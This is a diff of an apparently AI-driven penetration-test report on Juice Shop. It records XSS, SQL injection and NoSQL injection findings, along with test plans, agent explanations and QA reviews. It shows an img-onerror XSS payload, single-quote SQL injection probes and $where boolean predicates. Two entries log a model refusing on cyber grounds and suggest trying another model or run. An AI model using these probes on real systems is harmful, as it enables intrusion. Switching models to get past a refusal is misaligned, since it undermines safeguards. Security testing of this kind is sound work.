+##### Proof of concept
+
+⟦…⟧ marks what the proof rests on. All requests and responses: `evidence/T-040-bc1c1d1380921e85-poc.har`.
+
+The test agent chose the steps, excerpts and marks below; the Verifier found each in the record. It left out the excerpt of step 1, which is not an exact quote from its recorded answer.
+
+```text
+Test agent's account: An attacker-crafted link with an HTML payload in the q parameter causes the search page to render it via innerHTML, executing injected JavaScript (alert with the finding marker) in the victim's browser session.
+```
+
+**Attack · step 1** · `GET /#/search?q=%3Cimg%20src%3Dx%20onerror%3D%22alert(%27vrf007e8ddc%27.concat(%27cd40457…` as anonymous → 200, 9984 bytes, marker executed, 42 requests
+
+```text
+Test agent: Navigated to the search page with an HTML payload in the q parameter; the payload executed as script in the page.
+Verifier's observation: marker executed
+```
+
+```http
+GET / HTTP/1.1
+
+HTTP/1.1 200 OK
+content-type: text/html; charset=UTF-8
+```
+
+Cross-run key `frontend/src/app/search-result/search-result.component.ts|CWE-79` · files: `evidence/T-040-bc1c1d1380921e85-search-query-parameter-rendered-as-trusted-html.json`, `evidence/T-040-bc1c1d1380921e85-search-query-parameter-rendered-as-trusted-html.png`, `evidence/T-040-bc1c1d1380921e85-poc.har`, `evidence/T-040-bc1c1d1380921e85-search-query-parameter-rendered-as-trusted-html-http-1.png` · [test details](#details-t-040)
+
+<a id="t-035"></a>
+#### 🟨 T-035 · Stored DOM XSS — about.component.ts:120
+
+| Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
+| --- | --- | --- | --- | --- | --- |
+| 🟨 **Undecided**, low confidence | 🟠 High, unchanged | CWE-79 · XSS | clear | 2026-12-06 16:11 UTC | [F-035](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-035) |
+
+**Why not confirmed:** Agent's assessment: The source confirms the sink: about.component.ts:120 concatenates feedback comment into HTML and calls bypassSecurityTrustHtml before binding via [innerHTML], consistent with a stored DOM XSS if a feedback containing a script payload is ac….
+
+- **Deviation:** Could not complete the write step (POST feedback) because the tool controller repeatedly refused the only literal, source-evidenced feedback-submission routes as not matching the finding's declared routes, despite them being directly read from server.ts and feedback.service.ts in this session.
+
+**Requests**
+
+| Step | Request | Identity | Answer |
+| --- | --- | --- | --- |
+| 6 | `GET /rest/captcha` | anonymous | 200, 47 bytes |
+
+Cross-run key `frontend/src/app/about/about.component.ts|CWE-79` · files: `evidence/T-035-poc.har`, `evidence/T-035-stored-dom-xss-http-1.png` · [test details](#details-t-035)
+
+<a id="t-036"></a>
+#### 🟨 T-036 · Stored XSS — administration.component.ts:92
+
+| Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
+| --- | --- | --- | --- | --- | --- |
+| 🟨 **Undecided**, low confidence | 🟠 High, unchanged | CWE-79 · XSS | needs-attention | 2026-12-06 16:14 UTC | [F-036](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-036) |
+
+**Why not confirmed:** Agent's assessment: Source review confirms feedback.comment passes through a sanitizer whose active branch depends on challenge-flag state (security.sanitizeHtml vs security.sanitizeSecure in models/feedback.ts), and the admin UI binds comment/email via inner….
+
+**Requests**
+
+| Step | Request | Identity | Answer |
+| --- | --- | --- | --- |
+| 7 | `GET /rest/captcha` | anonymous | 200, 49 bytes |
+
+Cross-run key `frontend/src/app/administration/administration.component.ts|CWE-79` · files: `evidence/T-036-poc.har`, `evidence/T-036-stored-xss-http-1.png` · [test details](#details-t-036)
+
+<a id="t-037"></a>
+#### 🟨 T-037 · DOM XSS — data-export.component.ts:72
+
+| Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
+| --- | --- | --- | --- | --- | --- |
+| 🟨 **Undecided**, low confidence | 🟠 High, unchanged | CWE-79 · XSS | needs-attention | 2026-12-06 16:16 UTC | [F-037](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-037) |
+
+**Why not confirmed:** Agent's assessment: The finding concerns document.write of userData (username/email/memories/orders/reviews) returned by POST /rest/user/data-export.
+
+- **Deviation:** Could not identify an evidenced route to stored-inject the marker into a userData field before budget exhausted; no write or browser_check was performed, so neither confirmation nor a reproducible negative result could be established.
+
+Cross-run key `frontend/src/app/data-export/data-export.component.ts|CWE-79` · [test details](#details-t-037)
+
+<a id="t-039"></a>
+#### 🟨 T-039 · Product descriptions rendered as trusted HTML — search-result.component.ts:113
+
+| Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
+| --- | --- | --- | --- | --- | --- |
+| 🟨 **Undecided**, low confidence | 🟠 High, unchanged | CWE-79 · XSS | clear | 2026-12-06 16:17 UTC | [F-039](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-039) |
+
+**Why not confirmed:** Agent's assessment: The finding states the write path and server-side sanitization for product descriptions were not shown.
+
+**Requests**
+
+| Step | Request | Identity | Answer |
+| --- | --- | --- | --- |
+| 6 | `GET /rest/products/search?q=` | anonymous | 200, 26963 bytes |
+
+Cross-run key `frontend/src/app/search-result/search-result.component.ts|CWE-79` · files: `evidence/T-039-poc.har`, `evidence/T-039-product-descriptions-rendered-as-trusted-html-http-1.png` · [test details](#details-t-039)
+
+<a id="t-093"></a>
+#### 🟨 T-093 · DOM XSS — last-login-ip.component.ts:40
+
+| Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
+| --- | --- | --- | --- | --- | --- |
+| 🟨 **Undecided**, low confidence | 🟡 Medium, unchanged | CWE-79 · XSS | clear | 2026-12-06 16:20 UTC | [F-093](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-093) |
+
+**Why not confirmed:** Agent's assessment: The sink at last-login-ip.component.ts:40 uses bypassSecurityTrustHtml on payload.data.lastLoginIp from the decoded JWT, which would execute injected HTML/script if the stored value contains markup.
+
+Cross-run key `frontend/src/app/last-login-ip/last-login-ip.component.ts|CWE-79` · [test details](#details-t-093)
+
+<a id="t-094"></a>
+#### 🟨 T-094 · Tracked order ID rendered as trusted HTML — track-result.component.ts:49
+
+| Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
+| --- | --- | --- | --- | --- | --- |
+| 🟨 **Undecided**, low confidence | 🟡 Medium, unchanged | CWE-79 · XSS | needs-attention | 2026-12-06 16:20 UTC | [F-094](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-094) |
+
+**Why not confirmed:** Model refused to answer: Claude CLI call failed: model_refused (cyber, exit 1). Another model (--model) or a new run may get further.
+
+Cross-run key `frontend/src/app/track-result/track-result.component.ts|CWE-79` · [test details](#details-t-094)
+
+<a id="t-095"></a>
+#### 🟨 T-095 · Product description stored without sanitization — models/product.ts:54
+
+| Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
+| --- | --- | --- | --- | --- | --- |
+| 🟨 **Undecided**, low confidence | 🟡 Medium, unchanged | CWE-79 · XSS | clear | 2026-12-06 16:22 UTC | [F-095](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-095) |
+
+**Why not confirmed:** Agent's assessment: The finding concerns models/product.ts:54 where the description setter skips sanitization when restfulXssChallenge is enabled.
+
+- **Deviation:** Could not execute the write step required to store the XSS payload because the controller refused the POST /api/Products request as not matching an evidenced/declared route for this finding, despite server.ts source confirming the route exists. This blocked the full proof chain (store -&gt; render -&gt; execute).
+
+Cross-run key `models/product.ts|CWE-79` · [test details](#details-t-095)
+
+<a id="t-096"></a>
+#### 🟨 T-096 · User email and username setters skip sanitization — models/user.ts:60
+
+| Result | Severity | Weakness | Technical QA | Tested | In the assessment report |
+| --- | --- | --- | --- | --- | --- |
+| 🟨 **Undecided** | 🟡 Medium, unchanged | CWE-79 · XSS | not-reviewed | 2026-12-06 16:23 UTC | [F-096](../../../../../../results/juice-shop/appsec-assessment-juice-shop-standard.html#t-096) |
 
 **Why not confirmed:** Limit reached: the run's time limit; raise it with --max-duration.
 
-Cross-run key `routes/basketitems.ts|CWE-639` · [test details](#details-t-055)
+Cross-run key `models/user.ts|CWE-79` · [test details](#details-t-096)
 
 ## Appendix: test details
 
@@ -1549,23 +1262,22 @@ The test agent's plan and own words and the evidence review, per finding. They a
 **Test plan** (assumptions are not proof)
 
 ```yaml
-- step: 1
+- step: 5
   path: /rest/products/search
-  hypothesis: q is concatenated unsanitized into SQL LIKE clause; control-character probe checks for syntax-breaking
-    error vs balanced counterpart.
+  hypothesis: q is concatenated unsanitized into a single-quoted SQL LIKE string in routes/search.ts:23, so a quote-closing
+    predicate changes which products are returned.
 ```
 
 **Test agent's explanation** (not proof)
 
 ```text
-The control-character probe on the q parameter of GET /rest/products/search shows a stable, reproducible split: a single quote (') breaks the query causing a 500 engine error, while its balanced counterpart ('') restores a 200 success response, repeated twice with identical results (steps 2,3,8,9). This asymmetric behavior (error vs no error) for an unescaped quote vs. an escaped-looking balanced pair is consistent with q being concatenated unsanitized into a raw SQL string, as the finding describes for routes/search.ts:23. Double-quote and backtick controls did not break syntax (expected for a single-quoted SQL string context), which is consistent with the target's quoting style rather than refuting the finding. The Verifier's automated control set confirms the proof holds based on steps 2-13.
+The control-character probe showed a stable, reproducible asymmetry on the q parameter at /rest/products/search: a single unbalanced quote (apple') consistently caused a backend SQL engine error (status 500, engine_error true) across two repetitions, while the balanced counterpart (apple'') and the double-quote and backtick breaks/balances all returned normal 200 responses. This matches the hypothesis that q is concatenated unsanitized into a single-quoted SQL LIKE string in routes/search.ts:23, confirming unsanitized string interpolation leading to SQL injection. The double-quote and backtick probes behaving identically (no error) further isolates the single-quote as the SQL string delimiter in use, consistent with the source snippet read at step 1.
 ```
 
 **Other observations** (not verified)
 
 ```text
-Double-quote and backtick metacharacters did not break the query, consistent with a single-quoted SQL string context.
-Response bodies were withheld (body_withheld) but engine_error flag and status codes provided the behavioural signal.
+Source at routes/search.ts:23 confirms raw string interpolation of req.query.q into a SQL LIKE clause without parameter binding, matching the observed error/no-error split.
 ```
 
 #### Technical QA
@@ -1578,15 +1290,13 @@ A confirmed verdict whose proof check passed is not reviewed (VER-046).
 
 #### Evidence review
 
-Needs-attention after 1 of 2 correction rounds and 2 reviews. The review judges how the evidence is presented, not the verdict. No screenshot was shown to a model.
+Needs-attention after 2 of 2 correction rounds and 3 reviews. The review judges how the evidence is presented, not the verdict. Screenshots a model reviewed: `evidence/T-008-ee642c554ebaae1c-sql-injection-in-product-search-query-http-2.png`, `evidence/T-008-ee642c554ebaae1c-sql-injection-in-product-search-query-http-3.png`.
 
 ```text
-Repeated issues without improvement; correction loop stopped.
+Two correction rounds reached; unresolved issues remain.
 
 Open issues:
-- The excerpts show only status lines, with bodies withheld.
-- The comparison has no unquoted baseline, such as q=apple.
-- The rationale and summary cite routes/search.ts:23 and a LIKE clause.
+- The panel's summary cites routes/search.ts:23 as the concatenation claim, but no source excerpt or step-1 evidence is shown.
 ```
 
 </details>
@@ -1598,33 +1308,31 @@ Open issues:
 **Test plan** (assumptions are not proof)
 
 ```yaml
-- step: 3
+- step: 4
   path: /rest/user/login
-  hypothesis: The email field is concatenated unescaped into the SQL WHERE clause; a control-character probe to
-    detect syntax-breaking before structured injection test.
+  hypothesis: req.body.email is concatenated into raw SQL; a quote closing the literal plus comment alters WHERE
+    clause, bypassing password check.
 ```
 
 **Test agent's explanation** (not proof)
 
 ```text
-The control-character probe on the email field of /rest/user/login shows a single unescaped quote reliably breaks the backend SQL query (engine_error/500), while its balanced counterpart (two quotes) and other benign characters do not, across two repeated trials. This demonstrates req.body.email is concatenated unescaped into a raw SQL string as described in routes/login.ts:34, confirming the SQL injection sink is reachable and controllable by an unauthenticated POST body input, matching variant-001.
+The error_probe control-character probe demonstrated that an unbalanced single quote in the email field consistently causes a backend SQL engine error (500, engine_error=true), while the balanced counterpart with two quotes does not (401, engine_error=false). This was reproduced twice. This confirms req.body.email is concatenated unescaped into the raw SQL string at routes/login.ts:34, as the quote breaks query syntax causing a database error, and the balanced form restores valid syntax, proving the injection point exists exactly where the source shows string interpolation without parameterization.
 ```
 
 **Other observations** (not verified)
 
 ```text
-Single quote in email causes HTTP 500 with engine_error=true twice; its balanced double-quote counterpart returns 401 (no engine error) twice; double-quote and backtick characters do not break the query, consistent with single-quote-delimited string interpolation at the sink.
-Full login-bypass with JWT issuance (auth_artifact) could not be run because the tool required an operator-declared auth_checks protected resource, which was not available in this run's scope; this leaves the end-to-end bypass unobserved directly, though the error-probe result corroborates the described injection mechanism.
+Double-quote and backtick characters did not break the query, consistent with a single-quoted string literal context in the SQL.
+The 500/engine_error response for the unbalanced single quote and 401/no-error for the balanced quote form two stable, repeatable classes across two trials each.
 ```
 
 #### Technical QA
 
-not-reviewed. 1 technical reviews and 1 correction rounds for this variant; the finding shares at most two rounds. QA does not assign the technical verdict.
+not-reviewed. 0 technical reviews and 0 correction rounds for this variant; the finding shares at most two rounds. QA does not assign the technical verdict.
 
 ```text
-The follow-up QA asked for produced a checked proof, which is not reviewed (VER-046).
-QA interpretation from review 1. Step 3 (observed). The control-character error-probe ran successfully and recorded that unescaped quote/backtick characters break the query, confirming the email field reaches the raw SQL sink without escaping.
-QA interpretation from review 1. Step 4 (open). The second plan_test attempt repeated the same auth_artifact=true form already refused in step 2 instead of the alternative the tool's message implied would be accepted, leaving the login-bypass/JWT-issuance hypothesis untested on the live target.
+A confirmed verdict whose proof check passed is not reviewed (VER-046).
 ```
 
 #### Evidence review
@@ -1652,33 +1360,51 @@ not tested: the finding was already confirmed through variant-001
 <details>
 <summary>T-031: test plan, the test agent's explanation, evidence review</summary>
 
+**Test plan** (assumptions are not proof)
+
+```yaml
+- step: 4
+  path: /rest/products/:id/reviews
+  hypothesis: The product id path parameter is concatenated raw into a MongoDB $where JS predicate ('this.product
+    == ' + id); when the id is not cast with Number(), an attacker-controlled boolean JS expression in id changes
+    whether reviews for product 1 are returned.
+```
+
 **Test agent's explanation** (not proof)
 
 ```text
-indicative, not proven: Source (step 1) shows the $where injection path is only reachable when noSqlCommandChallenge is enabled (id passed as truncated string); otherwise id is Number()-cast, blocking injection. Runtime probe (step 6) with non-numeric id 'abc' returned 200 with an empty data array, consistent with the Number()-cast/NaN path being active rather than the string-truncation/injection path. The declared variant-001 plan_test was refused by the tool as requiring unavailable browser-navigation capability, so no formal boolean-injection experiment with generated true/false controls could be executed via http_request alone under the tool's constraints. No successful injection proof (differential true/false $where predicate behavior or sleep() timing) was obtained. Evidence suggests the currently active configuration does not expose the vulnerable code path, but this was not conclusively confirmed via a check_prerequisite against runtime-only evidence, and no injection experiment plan was accepted to generate controls. Earlier proof attempt was not accepted: step 3 precedes every plan; cite the controls of declared experiments
+indicative, not proven: step 1 is not an answered request; cite only the experiments' requests (steps 5-14). Agent's claim: The route source (step 1) shows id is cast with Number(req.params.id) unless the noSqlCommandChallenge is active, in which case it is only truncated. Testing variant-001 with a boolean JS predicate spliced after the numeric id token ('1 && (629756===629756)' vs '1 && (629756===634150)') produced identical results for both true and false controls across two repeated pairs (steps 6,7,8,9 and 11,12,13,14): every variant returned an empty data array (length 30, body {"status":"success","data":[]}), identical to each other but different from the baseline id=1 (steps 5,10, length 395, nonempty reviews). This is the behavioral signature expected when Number('1 && (...)') evaluates to NaN, so the $where predicate becomes 'this.product == NaN' regardless of the injected boolean — i.e. the predicate is not being evaluated as attacker-controlled JavaScript; the id is being coerced to NaN by Number(), consistent with the noSqlCommandChallenge being inactive in this running instance. True and false controls do not split into two stable classes; they answer alike, which per the proof rules supports a negative verdict. I attempted a second declared context (plain non-numeric id 'abc') to further corroborate the Number()-casting hypothesis but the controller refused it since it was not part of the accepted plan's generated control set, and the remaining budget does not permit declaring and running a second full plan. The available evidence (identical true/false responses on the one tested context, differing from baseline) is sufficient to show the injection is not currently exploitable under the active configuration, though the config path (challenge on/off) could not be independently confirmed via check_prerequisite since no recorded runtime text establishes it.
 ```
 
 **Other observations** (not verified)
 
 ```text
-GET /rest/products/1/reviews (step 3) returned 2 reviews normally.
-GET /rest/products/abc/reviews (step 6) returned 200 with an empty data array, consistent with Number('abc')=NaN rather than a $where string-injection path or a 400 error.
-plan_test for variant-001 was refused due to an unavailable required capability (browser-navigation), preventing generation of boolean true/false controls for the $where predicate.
-Runtime prerequisite noSqlCommandChallenge active (id passed as truncated string, enabling $where string injection) vs disabled (id cast with Number(), blocking injection): a non-numeric id yields 'Wrong Params' 400 if truncation/string path is active (invalid $where JS), or a 200 with empty data if Number()-cast to NaN is active: not-observed (recorded steps [6]).
-Runtime prerequisite Non-numeric id 'abc' causes Number('abc')=NaN cast, so 'this.product == NaN' matches no document and route returns 200 success with empty data array -- distinct from the truncation path which would pass 'abc' as a literal unterminated/invalid $where JS string and likely cause a 400 Wrong Params error instead: not-observed (recorded steps [6]).
+Baseline id=1 returns 2 reviews (395 bytes); all boolean-predicate variants (true and false) return an empty array (30 bytes), identical to each other, consistent with Number(id)=NaN casting rather than JS predicate evaluation.
+Source at showProductReviews.ts:31 shows Number() casting is applied unless noSqlCommandChallenge is enabled; truncation-only path was not independently confirmed as active at runtime.
+Prerequisite read: GET /rest/products/1/reviews, a request this finding's test needed but the assessment does not name (VER-047).
+Experiment without proof: the true predicates produced an empty observation; choose a signal present when the condition holds
 ```
 
 #### Technical QA
 
-clear. 2 technical reviews and 1 correction rounds for this variant; the finding shares at most two rounds. QA does not assign the technical verdict.
+needs-attention. 2 technical reviews and 1 correction rounds for this variant; the finding shares at most two rounds. QA does not assign the technical verdict.
 
 ```text
-No unresolved technical objections in the reviewed attempts.
-QA interpretation from review 1. Step 3 (observed). A plain GET to /rest/products/1/reviews via http_request (no browser) returned 200 with a normal two-review JSON body, confirming the route is reachable via simple HTTP requests without browser-navigation and establishing baseline behavior.
-QA interpretation from review 1. Step 4 (open). plan_test refused the boolean $where-predicate experiment citing a missing 'browser-navigation' capability drawn from variant-001's declared required_capabilities, even though the underlying request (step 3) was a plain HTTP GET; whether a direct http_request with crafted boolean/timing payloads could still distinguish the hypothesis was not explored before concluding inconclusive.
-QA interpretation from review 2. Step 3 (observed). Baseline GET /rest/products/1/reviews with numeric id returns 200 with two seeded reviews for product 1, establishing normal behavior.
-QA interpretation from review 2. Step 6 (observed). GET /rest/products/abc/reviews returns 200 with empty data array; this is consistent with the Number()-cast path (NaN match-nothing) being active, suggesting the injectable truncation path may not be live, but the tool's own check_prerequisite calls on this observation returned not-observed, so this interpretation was not formally confirmed.
-QA interpretation from review 2. Step 4 (open). plan_test for the boolean $where differential experiment was refused for requiring browser-navigation even though the route is reachable via plain http_request; no direct http_request with a crafted true/false predicate or sleep() timing payload was subsequently attempted, leaving the core injection hypothesis untested within the available budget.
+Technical objections remain; correction rounds or test steps are exhausted.
+QA interpretation from review 1. Step 5 (observed). Baseline id=1 returns 395 bytes with two reviews for product 1, establishing a working non-empty baseline response for a valid numeric id.
+QA interpretation from review 1. Step 6 (observed). True boolean predicate '1 && (629756===629756)' returns 30 bytes with an empty data array.
+QA interpretation from review 1. Step 7 (observed). False boolean predicate '1 && (629756===634150)' returns the identical 30-byte empty data array as the true predicate in step 6, with the pair reproduced again in steps 11-14.
+QA interpretation from review 1. Step 15 (open). The experiment tool flagged the chosen observation signal as unsuitable because both true and false predicates produced an empty result, and recommended either revising the observation, replanning with a corrected template/second context, or submitting a verdict the evidence supports; this second-context step has not yet been completed.
+QA interpretation from review 2. Step 5 (observed). Baseline id=1 returns a nonempty reviews array (length 395), establishing the control functions correctly reach the $where query path for a numeric id.
+QA interpretation from review 2. Step 6 (observed). True-predicate variant '1 && (629756===629756)' returns an empty array (length 30), identical in content/hash to the false-predicate variant at step 7, indicating no behavioral split under this single injected context.
+QA interpretation from review 2. Step 16 (open). A second context attempt (plain non-numeric id 'abc') was refused by the controller as outside the accepted plan's control set, leaving the two-declared-context requirement for a negative verdict unmet.
+QA interpretation from review 2. Step 17 (open). check_prerequisite call attempting to establish whether true/false responses differ (confirming predicate evaluation) was rejected on schema grounds and not retried, leaving the challenge-active/inactive runtime state unconfirmed independently of behavioral inference.
+
+Only one declared context (a bare boolean predicate spliced after the numeric id token, e.g. '1 && (629756===629756)') was tested across steps 5-14. Both true and false variants collapsed to an identical empty array, differing from the numeric baseline. Per the proof contract, a negative/inconclusive verdict citing 'not reproducible' needs true/false controls that answer alike in at least two declared contexts on the same input before it can be treated as conclusive of non-exploitability rather than a single failed splice shape.
+Follow-up question: Within the one remaining test step, can you declare and run a second context variant on id (e.g. a template that does not rely on Number() coercion succeeding, such as a quoted-string-style predicate or one that avoids leading characters Number() would reject) to see if it also collapses identically, satisfying the two-context requirement?
+
+The rationale attributes the identical empty responses to Number(req.params.id) producing NaN (i.e., the noSqlCommandChallenge being inactive) but this was inferred solely from response symmetry, not confirmed via check_prerequisite or any runtime-state read. The source itself (step 1, a read_source call, not an answered request) was explicitly excluded from citation by the proof contract, so the config-path claim rests on inference only.
+Follow-up question: Is there any permitted check_prerequisite call or disclosure route available within the remaining budget that can establish whether noSqlCommandChallenge is active in this instance, rather than relying purely on the behavioral inference from the identical true/false results?
 ```
 
 #### Evidence review
@@ -1698,32 +1424,35 @@ Review not started: no confirmed variant to present.
 **Test agent's explanation** (not proof)
 
 ```text
-indicative, not proven: Step 1 shows id is interpolated into a $where string, but the vulnerable path (quote injection) only activates when the reflectedXssChallenge flag is enabled (bypassing sanitization). Step 2 observed the filter actively stripping the quote character from id='abc'' (response showed orderId:'abc', quote removed), consistent with the filter being active in this instance, which per the finding's own description means the $where injection path is not reachable. The required boolean true/false $where predicate experiment (plan_test) could not be executed because variant-001 is declared to require browser-navigation, which is listed as unavailable for this run. Repeated plan_test attempts (steps 5, 8, 9) were refused: first for a schema issue (missing baseline), then for missing observation declaration, then definitively for the unavailable browser-navigation capability. No alternate evidenced route or input was available to substitute. Therefore no behavioural-difference proof could be obtained, and the one diagnostic request available (step 2) is consistent with the filter blocking injection rather than confirming it. Earlier proof attempt was not accepted: step 2 precedes every plan; cite the controls of declared experiments
+Source confirms id is spliced into a $where JS predicate without sanitization when the challenge flag is off (step 1), and route mapping is confirmed (step 5). A harmless marker request returned a normal single-record response (step 7), and admin-1's own order-history listing was fetched only as prerequisite evidence to obtain a legitimate orderId (step 10). However, the required plan_test for boolean/js_predicate_template proof was rejected twice for missing arguments (steps 9, 11) and the run's decision budget was exhausted before a corrected plan with a valid observation pointer could be submitted and its generated true/false controls executed. No behavioural-difference proof (true vs false predicate split) was actually run against the target, so the injection primitive is not demonstrated at runtime despite supportive static evidence.
 ```
 
 **Other observations** (not verified)
 
 ```text
-routes/trackOrder.ts:18 interpolates id into a $where string without quoting escape
-The character-stripping filter (routes/trackOrder.ts:15) was observed active: a trailing quote in the path id was removed before reaching the $where predicate (step 2)
-The required boolean true/false injection experiment for variant-001 could not run because it needs browser-navigation, which this run reports as unavailable
-No alternate request path or capability was available to complete the proof within this run's declared variant
-Runtime prerequisite The filter that strips non-word/non-hyphen characters (including quotes) from id is active, blocking quote-breakout injection: observed (recorded steps [2]).
+routes/trackOrder.ts:18 interpolates req.params.id directly into a MongoDB $where string predicate without parameterization when the reflectedXssChallenge flag is off
+A baseline request with a benign marker-containing id returned a normal single order placeholder (step 7), confirming the endpoint is reachable unauthenticated
+admin-1's order-history was read only to obtain a legitimate seeded orderId for use as a baseline in a planned js_predicate_template boolean test (step 10)
+The plan_test tool twice rejected the js_predicate_template boolean plan for missing a required observation argument (pointer/text), and no further planning attempt was possible within the remaining decision budget
+Prerequisite read: GET /rest/order-history, a request this finding's test needed but the assessment does not name (VER-047).
 ```
 
 #### Technical QA
 
-clear. 2 technical reviews and 1 correction rounds for this variant; the finding shares at most two rounds. QA does not assign the technical verdict.
+needs-attention. 1 technical reviews and 0 correction rounds for this variant; the finding shares at most two rounds. QA does not assign the technical verdict.
 
 ```text
-No unresolved technical objections in the reviewed attempts.
-QA interpretation from review 1. Step 1 (observed). Source confirms the id filter (strips non-word/non-hyphen chars) applies only when reflectedXssChallenge is disabled; otherwise only a 60-char truncation occurs before interpolation into the $where string.
-QA interpretation from review 1. Step 2 (observed). A live request with id=abc' returned orderId:"abc" with the quote stripped, showing the restrictive filter is active in this running instance for that single input.
-QA interpretation from review 1. Step 5 (open). The planned boolean (true/false predicate) comparative test failed with a schema error and was never successfully executed, so no direct behavioral-difference evidence for or against injection was produced.
-QA interpretation from review 2. Step 1 (observed). Source confirms id is interpolated into a $where string; the quote-stripping filter applies only when reflectedXssChallenge is disabled, otherwise only truncation applies.
-QA interpretation from review 2. Step 2 (observed). A live request with id="abc'" returned the quote stripped (orderId:"abc"), consistent with the filter being active in this running instance, i.e. the quote-breakout path appears not reachable under the current configuration.
-QA interpretation from review 2. Step 9 (open). The declared boolean true/false $where comparison needed to positively confirm or rule out injection could not be executed because variant-001 requires browser-navigation, which is unavailable in this run's capabilities; this is an unmet prerequisite rather than an agent error.
-QA interpretation from review 2. Step 3 (open). No step independently confirmed the runtime state of the reflectedXssChallenge flag via read_context or another side-channel; the filter-active inference from step 2 is indirect and remains open, but no further correction rounds remain to pursue it.
+Technical objections remain; correction rounds or test steps are exhausted.
+QA interpretation from review 1. Step 1 (observed). Source confirms id is spliced unsanitized into a $where JS string predicate when the reflectedXssChallenge flag is on, with only truncation applied in that branch.
+QA interpretation from review 1. Step 5 (observed). Route registration confirmed: GET /rest/track-order/:id maps to trackOrder() handler, establishing reachability of the evidenced code path.
+QA interpretation from review 1. Step 9 (open). plan_test for a boolean/js_predicate_template proof was rejected for invalid arguments; no true/false predicate pair was sent to the target, leaving the core injection claim unverified at runtime.
+QA interpretation from review 1. Step 11 (open). Second plan_test attempt was rejected for missing an observation pointer/text declaration; budget was exhausted before a corrected, executable boolean test could be run.
+
+The two plan_test calls (steps 9 and 11) were both rejected for argument errors before any boolean true/false injection pair was actually executed against the target. No request pair demonstrating a behavioral difference via the $where splice was sent. Step 7's response only shows baseline behavior with no injected quote, so it does not itself test the hypothesis.
+Follow-up question: Can a corrected plan_test call with a valid js_predicate_template and a proper observation pointer/text be submitted to run the true/false predicate pair against /rest/track-order/:id using the legitimate orderId from step 10, before budget exhaustion?
+
+Runtime reachability of the vulnerable unsanitized branch depends on whether challenges.reflectedXssChallenge is enabled; this was listed as an unknown in verification_context and never resolved by any observed step.
+Follow-up question: Can a source/config read confirm whether the reflectedXssChallenge flag is active in this run, since that determines whether the sanitizing filter or only truncation applies to the id parameter?
 ```
 
 #### Evidence review
@@ -1740,155 +1469,36 @@ Review not started: no confirmed variant to present.
 <details>
 <summary>T-091: test plan, the test agent's explanation, evidence review</summary>
 
-**Test agent's explanation** (not proof)
-
-```text
-Claude CLI call failed: model_refused (cyber, exit 1)
-```
-
-#### Technical QA
-
-needs-attention. 2 technical reviews and 1 correction rounds for this variant; the finding shares at most two rounds. QA does not assign the technical verdict.
-
-```text
-Technical objections remain; correction rounds or test steps are exhausted.
-
-No test steps were executed for this variant. The steps array contains only a prior qa_feedback meta-entry; no http_request, derive_request, read_source, or check_prerequisite actions were recorded against routes/likeProductReviews.ts or POST /rest/products/reviews. The proposed verdict of 'inconclusive' is attributed to an upstream model call failure, not to any observed control, response, or source evidence. This is a pure coverage gap, not a tested-and-limited result.
-Follow-up question: Can a test be run that (a) uses read_source/find_source to confirm body.id flows unmodified into the Mongoose _id predicate at likeProductReviews.ts:35, and (b) sends an operator-document id (per confirming_inputs: operator_challenge or js_predicate_template) to POST /rest/products/reviews under an authenticated identity, recording the response and any observable effect on multiple reviews?
-
-It is unconfirmed whether the deployed route is reachable as described (i.e., registered in server.ts without additional validation middleware) and whether the running Mongoose/Mongo driver version coerces or rejects object-typed _id values before reaching the handler at line 35. Source alone does not establish this; no runtime check was attempted.
-Follow-up question: Does a read_source check of server.ts route registration plus the Mongoose model schema for Review confirm the route is reachable unauthenticated-of-validation and that _id is not strictly typed/cast before the query executes?
-
-No baseline (control) request with a normal scalar id was sent for comparison against the operator-document payload, so there is no basis yet to distinguish 'one request matches and modifies many reviews' from ordinary single-document update behavior.
-Follow-up question: Can a baseline request with a plain existing review id be sent first (recording the single affected review), followed by the operator-document payload, to compare how many/which reviews are affected between the two attempts under the same identity?
-```
-
-#### Evidence review
-
-Not-reviewed after 0 of 2 correction rounds and 0 reviews. The review judges how the evidence is presented, not the verdict. No screenshot was shown to a model.
-
-```text
-Review not started: no confirmed variant to present.
-```
-
-</details>
-
-<a id="details-t-041"></a>
-<details>
-<summary>T-041: test plan, the test agent's explanation, evidence review</summary>
-
 **Test plan** (assumptions are not proof)
 
 ```yaml
-- step: 1
-  path: /rest/memories
-  hypothesis: GET /rest/memories is reachable without credentials and returns the same memory list with joined user
-    records as a signed-in account.
+- step: 6
+  path: /rest/products/reviews
+  hypothesis: The id field in POST /rest/products/reviews is used directly as a MongoDB _id filter; control-character
+    probe checks for engine errors.
+- step: 12
+  path: /rest/products/reviews
+  hypothesis: The id field in POST /rest/products/reviews is passed directly as the _id filter to MongoDB without
+    sanitization, so a NoSQL operator document (e.g. $ne) can be injected to match an arbitrary review instead of
+    an exact _id string, demonstrating operator injection.
 ```
 
 **Test agent's explanation** (not proof)
 
 ```text
-GET /rest/memories returned 200 with an identical 6183-byte body without credentials and as account-1. A random path returned 500, so the answer is specific to the route. Anyone can read the memory list and its joined user records.
-```
-
-#### Technical QA
-
-clear. 1 technical reviews and 0 correction rounds for this variant; the finding shares at most two rounds. QA does not assign the technical verdict.
-
-```text
-No unresolved technical objections in the reviewed attempts.
-QA interpretation from review 1. Step 2 (observed). Signed-in account-1 got 200 with a 6183-byte body from GET /rest/memories. The body was compared in code and withheld.
-QA interpretation from review 1. Step 3 (observed). The same request with no credentials got 200 and an identical 6183-byte body. The excerpt shows joined User records with email, password hash field, deluxeToken and totpSecret fields. This is sensitive data, not just a public memory list.
-QA interpretation from review 1. Step 4 (observed). A random /rest path with no credentials returned 500. This control shows the 200 is specific to the memories route and not a generic response.
-```
-
-#### Evidence review
-
